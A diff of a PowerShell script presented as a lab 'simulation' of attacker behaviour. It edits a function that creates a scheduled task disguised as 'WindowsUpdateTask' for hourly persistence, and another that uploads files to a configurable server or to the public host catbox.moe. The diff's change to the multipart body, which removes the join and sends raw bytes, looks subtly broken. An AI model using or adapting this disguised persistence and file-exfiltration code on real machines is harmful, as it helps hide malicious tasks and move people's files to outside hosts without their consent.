@@ -10,7 +10,7 @@
 # ----------------------------------------------------------------------
 # CONFIGURATION - Change these to match your lab setup
 # ----------------------------------------------------------------------
-$exfilServer = "http://your-lab-server:8080"   # Leave as-is if using catbox.moe (see exfiltration function)
+$exfilServer = "http://your-lab-server:8080"   # Leave as-is if using catbox.moe
 $taskName    = "WindowsUpdateTask"              # Persistence task name
 # ----------------------------------------------------------------------
 
@@ -23,7 +23,6 @@ function Setup-Persistence {
     Write-Host "[Simulation] Creating persistence mechanism..." -ForegroundColor Yellow
 
     # Create a trigger that runs daily at 09:00 and repeats every hour for 24 hours
-    # (Adjust as needed: remove repetition for a simple daily task)
     $startTime = (Get-Date "09:00").ToString("HH:mm")
     $trigger = New-ScheduledTaskTrigger -Once -At $startTime `
         -RepetitionInterval (New-TimeSpan -Hours 1) `
@@ -49,8 +48,7 @@ function Setup-Persistence {
         Write-Warning "[Simulation] Failed to create scheduled task: $_"
     }
 
-    # Optional: Log to Windows Event Log (requires admin rights to create source)
-    # Uncomment only if running as administrator
+    # Optional event log (requires admin rights) – commented out to avoid errors
     # if (-not [System.Diagnostics.EventLog]::SourceExists("Windows Update")) {
     #     New-EventLog -LogName Application -Source "Windows Update"
     # }
@@ -79,6 +77,9 @@ function Simulate-Exfiltration {
         Write-Host "[Simulation] Created sample file: $($sampleFiles[0])" -ForegroundColor Gray
     }
     if (-not (Test-Path $sampleFiles[1])) {
+        # Ensure Desktop directory exists (it always does, but just in case)
+        $desktopPath = Split-Path $sampleFiles[1] -Parent
+        if (-not (Test-Path $desktopPath)) { New-Item -ItemType Directory -Path $desktopPath -Force | Out-Null }
         "Sample notes file for exfiltration demo." | Out-File $sampleFiles[1] -Encoding UTF8
         Write-Host "[Simulation] Created sample file: $($sampleFiles[1])" -ForegroundColor Gray
     }
@@ -107,9 +108,9 @@ function Simulate-Exfiltration {
                     "Content-Disposition: form-data; name=`"fileToUpload`"; filename=`"$fileName`"",
                     "Content-Type: application/octet-stream",
                     "",
-                    [System.IO.File]::ReadAllText($file),
+                    [System.IO.File]::ReadAllBytes($file),
                     "--$boundary--"
-                ) -join $lineBreak
+                )
 
                 $response = Invoke-RestMethod -Uri $uri -Method Post -ContentType $contentType -Body $bodyLines
                 Write-Host "[Simulation] Upload successful! File URL: $response" -ForegroundColor Green
